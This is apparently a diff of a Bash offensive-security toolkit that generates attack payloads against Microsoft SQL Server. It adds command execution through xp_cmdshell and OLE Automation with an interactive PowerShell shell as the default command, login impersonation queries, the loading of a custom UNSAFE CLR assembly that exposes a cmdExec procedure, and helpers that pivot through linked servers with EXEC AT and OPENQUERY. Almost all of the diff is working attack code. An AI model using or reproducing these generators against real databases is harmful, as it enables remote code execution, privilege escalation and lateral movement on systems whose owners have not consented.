@@ -497,16 +497,39 @@ get_mssql_injection() {
     if [[ -z "$cmd" ]]; then
         cmd=$(get_powershell_interactive_shell)
     fi
-    echo "EXEC sp_configure 'show advanced options', 1;RECONFIGURE;EXECUTE sp_configure 'xp_cmdshell',1; RECONFIGURE; EXECUTE xp_cmdshell '$cmd' --//"
+    if [[ -z "$mssql_injection_method" ]]; then
+        mssql_injection_method="xp_cmdshell"
+    fi
+    if [[ "$mssql_injection_method" == "xp_cmdshell" ]]; then
+        echo "EXEC sp_configure 'show advanced options', 1;RECONFIGURE;EXECUTE sp_configure 'xp_cmdshell',1; RECONFIGURE; EXECUTE xp_cmdshell '$cmd' --//"
+    elif [[ "$mssql_injection_method" == "ole_automation" ]]; then
+        echo "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE; DECLARE @shell INT; EXEC sp_OACreate 'WScript.Shell', @shell OUT; EXEC sp_OAMethod @shell, 'Run', NULL, '$cmd'; --//"
+    else
+        echo "Unsupported mssql injection method: $mssql_injection_method"
+    fi
 }
 
 get_mssql_impersonation() {
 
-    echo "Select distinct b.name from sys.server_permissions a inner join sys.server_principals b on a.grantor_principal_id = b.principal_id where a.permission_name = 'IMPERSONATE';"
-    echo "execute as login = '[username]';"
-    echo 'select system_user;'
-    echo "select is_srvrolemember('sysadmin');"
-    echo "execute as user = '[username]';"
+    if [[ -z "$target_username" ]]; then
+        target_username="sa"
+    fi
+    if [[ -z "$impersonation_type" ]]; then
+        impersonation_type="login"
+    fi
+    if [[ "$impersonation_type" == "login" ]]; then
+        echo "Select distinct b.name from sys.server_permissions a inner join sys.server_principals b on a.grantor_principal_id = b.principal_id where a.permission_name = 'IMPERSONATE';"
+        echo 'select system_user;'
+        echo "execute as login = '$target_username';"
+        echo 'select system_user;'
+    elif [[ "$impersonation_type" == "user" ]]; then
+        echo 'Select user_name();'
+        echo 'use msdb;'
+        echo "execute as user = 'dbo';"
+        echo 'select user_name();'
+    fi
+    #echo "select is_srvrolemember('sysadmin');"
+    #echo "execute as user = '$target_username';"
 
 }
 
@@ -523,6 +546,94 @@ get_mssql_unc_path_injection() {
     echo "EXEC master..xp_dirtree \"$unc_path\";"
 }
 
+create_mssql_custom_assembly() {
+    if [[ -z "$target_assembly_dll" ]]; then
+        sql_project_output_format="library"
+        compile_sql_program
+        target_assembly_dll="$target_build_dir/$sql_src_dir.dll"
+    fi
+    local target_sql_exec_location=""
+    if [[ ! -z $target_sql_linked_server ]]; then
+        target_sql_exec_location="AT $target_sql_linked_server"
+    fi
+    output_cmd=""
+    local initial_cmd=""
+    if [[ ! -z $1 ]]; then
+        initial_cmd=$1
+    fi
+    output_cmd+="$(process_exec_commands "$initial_cmd sp_configure 'show advanced options',1; RECONFIGURE;")"
+    output_cmd+="$(process_exec_commands "$initial_cmd sp_configure 'clr enabled',1; RECONFIGURE;")"
+    output_cmd+="$(process_exec_commands "$initial_cmd sp_configure 'clr strict security', 0; RECONFIGURE;")"
+    if [[ ! -f "$target_assembly_dll" ]]; then
+        echo "Error: DLL file not found at $target_assembly_dll"
+        return 1
+    fi
+    local assembly=$(cat $target_assembly_dll | xxd -p | tr -d '\n')
+    output_cmd+="$(process_exec_commands "$initial_cmd DROP PROCEDURE IF EXISTS [dbo].[cmdExec];")"
+    output_cmd+="$(process_exec_commands "$initial_cmd DROP ASSEMBLY IF EXISTS [myAssembly];")"
+    output_cmd+="$(process_exec_commands "$initial_cmd CREATE ASSEMBLY myAssembly FROM 0x$assembly WITH PERMISSION_SET = UNSAFE;")"
+    output_cmd+="$(process_exec_commands "$initial_cmd EXEC ('CREATE PROCEDURE [dbo].[cmdExec] @execCommand NVARCHAR (4000) AS EXTERNAL NAME [myAssembly].[StoredProcedures].[cmdExec];')")"
+    echo "$output_cmd"
+}
+
+delete_mssql_custom_assembly() {
+    output_cmd=""
+    output_cmd+="$(process_exec_commands "$initial_cmd DROP PROCEDURE IF EXISTS [dbo].[cmdExec];")"
+    output_cmd+="$(process_exec_commands "$initial_cmd DROP ASSEMBLY IF EXISTS [myAssembly];")"
+    echo "$output_cmd"
+}
+
+process_exec_commands() {
+    local sql_cmd="$1"
+    sql_cmd=$(escape_sql_quotes "$sql_cmd")
+    local target_sql_exec_location=""
+    if [[ ! -z $target_sql_linked_server ]]; then
+        target_sql_exec_location="AT $target_sql_linked_server"
+    fi    
+    if [[ ! -z "$target_sql_linked_server" ]]; then
+        sql_cmd="EXEC ('$sql_cmd') $target_sql_exec_location;"
+        echo "$sql_cmd"
+    else
+        sql_cmd="EXEC ('$sql_cmd');"
+        echo "$sql_cmd"
+    fi
+}
+
+double_process_exec_commands() {
+    local sql_cmd="$1"
+    local linked_out_server="$2"
+    local linked_in_server="$3"
+    target_sql_linked_server="$linked_in_server"
+    sql_cmd=$(process_exec_commands "$sql_cmd")
+    target_sql_linked_server="$linked_out_server"
+    sql_cmd=$(process_exec_commands "$sql_cmd")
+    output_cmd="$sql_cmd"
+    echo "$output_cmd"
+}
+
+
+
+process_open_query() {
+    local sql_cmd="$1"
+    if [[ ! -z "$target_sql_linked_server" ]]; then
+        get_sql_command_open_query "$target_sql_linked_server" "$sql_cmd"
+    else
+        echo "$sql_cmd"
+    fi
+}
+
+double_process_open_query() {
+    local sql_cmd="$1"
+    local linked_out_server="$2"
+    local linked_in_server="$3"
+    target_sql_linked_server="$linked_in_server"
+    sql_cmd=$(process_open_query "$sql_cmd")
+    target_sql_linked_server="$linked_out_server"
+    sql_cmd=$(process_open_query "$sql_cmd")
+    output_cmd="$sql_cmd"
+    echo "$output_cmd"
+}
+
 compile_sql_program() {
     if [[ -z "$sql_src_dir" ]]; then
         sql_src_dir="SQL"
@@ -534,7 +645,33 @@ compile_sql_program() {
     if [[ ! -f "$sql_src_dir/$sql_src_dir.csproj" ]]; then
         cp "$sql_src_dir/SQL.csproj" "$sql_src_dir/$sql_src_dir.csproj"
     fi
-    build_dotnet "$sql_src_dir"
+    if [[ -z "$sql_project_output_format" ]]; then
+        sql_project_output_format="Exe"
+    fi
+    sed -i -E 's/Exe/'"$sql_project_output_format"'/g' "$sql_src_dir/$sql_src_dir.csproj"
+    build_dotnet "$sql_src_dir" 
     unzip -o "$target_zip_file"
-    generate_windows_download "$target_build_dir/$sql_src_dir.exe" "$sql_src_dir.exe"
+    output_cmd=$(generate_windows_download "$target_build_dir/$sql_src_dir.exe" "$sql_src_dir.exe")
+    echo "$output_cmd"
+}
+
+get_sql_exe_command() {
+    local server="$1"
+    local database="$2"
+    local sql_cmd="$3"
+    sql_cmd=$(minimize_script "$sql_cmd")
+    sql_cmd=$(escape_double_quotes "$sql_cmd")
+    echo ".\SQL.exe $server $database --% \"$sql_cmd\""
+}
+
+get_sql_command_open_query() {
+    local target_server="$1"
+    local sql_cmd="$2"
+    output_cmd=""
+    sql_cmd=$(escape_sql_quotes "$sql_cmd")
+    sql_cmd=$(minimize_script "$sql_cmd")
+    sql_cmd=$(escape_double_quotes "$sql_cmd")
+    output_cmd+="SELECT * FROM OPENQUERY(\"$target_server\", '$sql_cmd');"
+    echo "$output_cmd"
+
 }
